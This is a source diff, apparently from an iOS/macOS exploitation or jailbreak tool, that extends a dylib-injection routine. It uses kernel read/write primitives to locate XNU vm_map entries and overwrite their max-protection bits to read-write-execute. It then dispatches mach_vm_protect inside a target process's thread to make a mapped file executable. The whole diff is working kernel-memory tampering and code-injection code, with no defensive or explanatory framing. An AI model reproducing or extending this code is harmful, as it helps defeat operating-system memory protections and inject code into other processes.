@@ -12151,35 +12151,89 @@ static BOOL RCDuoInjectDylibBodyLocal(
                                 node = child;
                             }
                         }
+                        if (!entry) {
+                            /* Fallback: vm_map_header links (prev at +0x08,
+                             * next at +0x10). The mmap just happened, so it
+                             * may be the last entry. */
+                            const int32_t loff[2] = { 0x08, 0x10 };
+                            for (int li = 0; li < 2 && !entry; ++li) {
+                                uint64_t lraw = 0, lst = 0, len = 0, lp = 0;
+                                if (!RCRead64(vmMap + loff[li], &lraw, NULL,
+                                              @"probe link ptr"))
+                                    continue;
+                                lp = RCDuoSafeKernelPointer(lraw);
+                                if (!lp) continue;
+                                if (!RCRead64(lp + 0x10, &lst, NULL,
+                                              @"probe link start") ||
+                                    !RCRead64(lp + 0x18, &len, NULL,
+                                              @"probe link end")) {
+                                    RCLog(logger,
+                                          @"RC DUO INJECT file_probe step=link_read_failed off=0x%x entry=0x%016llx",
+                                          loff[li], (unsigned long long)lp);
+                                    continue;
+                                }
+                                RCLog(logger,
+                                      @"RC DUO INJECT file_probe step=link_cand off=0x%x entry=0x%016llx start=0x%016llx end=0x%016llx",
+                                      loff[li], (unsigned long long)lp,
+                                      (unsigned long long)lst,
+                                      (unsigned long long)len);
+                                if (lst < len && fileMap >= lst && fileMap < len) {
+                                    entry = lp;
+                                    RCLog(logger,
+                                          @"RC DUO INJECT file_probe step=vm_entry_hit layout=3 entry=0x%016llx start=0x%016llx end=0x%016llx",
+                                          (unsigned long long)entry,
+                                          (unsigned long long)lst,
+                                          (unsigned long long)len);
+                                }
+                            }
+                        }
                         if (entry) {
                             uint64_t f38 = 0, f48 = 0;
                             RCRead64(entry + 0x38, &f38, NULL, @"probe flags38");
                             RCRead64(entry + 0x48, &f48, NULL, @"probe flags48");
                             uint32_t lo38 = (uint32_t)f38, lo48 = (uint32_t)f48;
-                            uint32_t prot38 = (lo38 >> 4) & 7, max38 = (lo38 >> 8) & 0xf;
-                            uint32_t prot48 = (lo48 >> 4) & 7, max48 = (lo48 >> 8) & 0xf;
-                            RCLog(logger,
-                                  @"RC DUO INJECT file_probe step=flags_probe q38=0x%016llx prot=%u max=%u q48=0x%016llx prot=%u max=%u",
-                                  (unsigned long long)f38, prot38, max38,
-                                  (unsigned long long)f48, prot48, max48);
-                            uint32_t foff = 0x38;
+                            uint32_t foff = 0x38, fqlo = lo38, fmaxshift = 8;
                             uint64_t fq = f38;
-                            if (!(prot38 == 3 && (max38 == 3 || max38 == 7 ||
-                                                  max38 == 5)) &&
-                                (prot48 == 3 && (max48 == 3 || max48 == 7 ||
-                                                 max48 == 5))) {
-                                foff = 0x48;
-                                fq = f48;
+                            BOOL gotFlags = NO;
+                            /* Try both candidate offsets and both bit-offset
+                             * guesses: old guess (prot>>4, max>>8) and the
+                             * public XNU layout (prot>>7, max>>11). */
+                            for (uint32_t ci = 0; ci < 2 && !gotFlags; ++ci) {
+                                uint64_t q = (ci == 0) ? f38 : f48;
+                                uint32_t lo = (uint32_t)q;
+                                for (uint32_t hi = 0; hi < 2; ++hi) {
+                                    uint32_t pshift = (hi == 0) ? 4 : 7;
+                                    uint32_t mshift = (hi == 0) ? 8 : 11;
+                                    uint32_t pr = (lo >> pshift) & 7;
+                                    uint32_t mx = (lo >> mshift) & 0xf;
+                                    RCLog(logger,
+                                          @"RC DUO INJECT file_probe step=flags_probe off=0x%x lo=0x%08x shift=%u prot=%u max=%u",
+                                          (ci == 0) ? 0x38 : 0x48, lo,
+                                          pshift, pr, mx);
+                                    if (!gotFlags && pr == 3 &&
+                                        (mx == 3 || mx == 5 || mx == 7)) {
+                                        gotFlags = YES;
+                                        foff = (ci == 0) ? 0x38 : 0x48;
+                                        fq = q;
+                                        fqlo = lo;
+                                        fmaxshift = mshift;
+                                    }
+                                }
                             }
-                            uint32_t fl = (uint32_t)fq;
-                            uint32_t newFl = (fl & ~((uint32_t)0xf << 8)) |
-                                ((uint32_t)7 << 8);
+                            if (!gotFlags) {
+                                foff = 0x38;
+                                fq = f38;
+                                fqlo = lo38;
+                                fmaxshift = 8;
+                            }
+                            uint32_t fl = fqlo;
+                            uint32_t newFl = (fl & ~((uint32_t)0xf << fmaxshift)) |
+                                ((uint32_t)7 << fmaxshift);
                             uint64_t newQ = (fq & ~(uint64_t)0xffffffffULL) |
                                 (uint64_t)newFl;
                             RCLog(logger,
-                                  @"RC DUO INJECT file_probe step=entry_flags off=0x%x old=0x%08x new=0x%08x prot=%u max=%u",
-                                  foff, fl, newFl, (fl >> 4) & 7,
-                                  (fl >> 8) & 0xf);
+                                  @"RC DUO INJECT file_probe step=entry_flags off=0x%x old=0x%08x new=0x%08x maxshift=%u",
+                                  foff, fl, newFl, fmaxshift);
                             uint64_t rb = 0;
                             if (RCWrite64(entry + foff, newQ, NULL,
                                           @"probe entry max patch") &&
@@ -12207,14 +12261,34 @@ static BOOL RCDuoInjectDylibBodyLocal(
                                       @"RC DUO INJECT file_probe step=mach_vm_protect_rx disp=%d kr=0x%llx",
                                       mprotDispOK,
                                       (unsigned long long)mprotRet);
+                                if (mprotDispOK && mprotRet != 0) {
+                                    uint64_t mprotCopyRet = ~0ULL;
+                                    BOOL copyDispOK = machVmProtectFn &&
+                                        RCDuoRemoteDispatch(signer, targetThread,
+                                            targetOriginalOptions, exceptionPort,
+                                            pending, pendingActive, machVmProtectFn,
+                                            (uint64_t[]){ taskPort, fileMap, 0x34000,
+                                                0, 0x10 | 5 }, 5, NULL, 0,
+                                            &mprotCopyRet, logger, &operationError,
+                                            @"file-probe-mach-vm-protect-copy");
+                                    RCLog(logger,
+                                          @"RC DUO INJECT file_probe step=mach_vm_protect_copy disp=%d kr=0x%llx",
+                                          copyDispOK,
+                                          (unsigned long long)mprotCopyRet);
+                                    if (copyDispOK && mprotCopyRet == 0) {
+                                        mprotRet = 0;
+                                    }
+                                }
                                 uint64_t postFq = 0;
                                 if (RCRead64(entry + foff, &postFq, NULL,
                                              @"probe entry flags post")) {
                                     uint32_t pf = (uint32_t)postFq;
+                                    uint32_t ppshift = (fmaxshift == 11) ? 7 : 4;
                                     RCLog(logger,
-                                          @"RC DUO INJECT file_probe step=entry_flags_post off=0x%x value=0x%08x prot=%u max=%u",
-                                          foff, pf, (pf >> 4) & 7,
-                                          (pf >> 8) & 0xf);
+                                          @"RC DUO INJECT file_probe step=entry_flags_post off=0x%x value=0x%08x maxshift=%u prot=%u max=%u",
+                                          foff, pf, fmaxshift,
+                                          (pf >> ppshift) & 7,
+                                          (pf >> fmaxshift) & 0xf);
                                 }
                                 if (mprotDispOK && mprotRet == 0) {
                                     uint64_t callArgs[4] = { 0x1234, 0, 0, 0 };
